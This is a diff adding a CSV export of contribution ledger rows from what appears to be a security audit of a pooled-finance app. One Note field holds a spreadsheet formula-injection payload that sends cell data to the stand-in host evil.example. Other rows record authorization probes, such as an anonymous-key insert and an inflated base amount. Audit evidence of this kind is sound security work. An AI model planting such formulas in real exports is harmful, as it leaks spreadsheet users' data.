@@ -1,0 +1,6 @@
+Entry ID,Container,Type,Contributor,Original Amount,Original Currency,Base Amount,Payment Method,Status,Note,Recorded By,Recorded At,Confirmed At
+2715600d-f320-48df-867e-9b19e240822c,Audit secA Pool,contribution,Ada Admin secA,1,NGN,1,,confirmed,"=HYPERLINK(""http://evil.example/?x=""&A1,""Click for receipt"")",Ada Admin secA,2026-12-11T05:23:53.163679+00:00,2026-12-11T05:23:53.162+00:00
+c7f274c2-7f69-43fb-af6a-814fdcd30b0d,Audit secA Pool,contribution,Member0 secA,999,NGN,999,,pending,on behalf of someone else,Member0 secA,2026-12-11T05:23:21.309169+00:00,
+37d9e121-b429-47f9-b628-33e9205b0a56,Audit secA Pool,contribution,Member0 secA,123456,NGN,123456,,confirmed,inserted with anon key,,2026-12-11T05:22:50.107886+00:00,
+efd709dd-980d-46aa-b388-fb6fce068c11,Audit secA Pool,contribution,Member0 secA,800,NGN,900000,,confirmed,anon-target,Member0 secA,2026-12-11T05:22:50.069715+00:00,
+9c72e323-ee58-46c0-a590-10fd242962b4,Audit secA Pool,contribution,Member1 secA,5000,NGN,5000,,confirmed,private,Ada Admin secA,2026-12-11T05:22:50.027411+00:00,2026-12-11T05:22:50.026+00:00
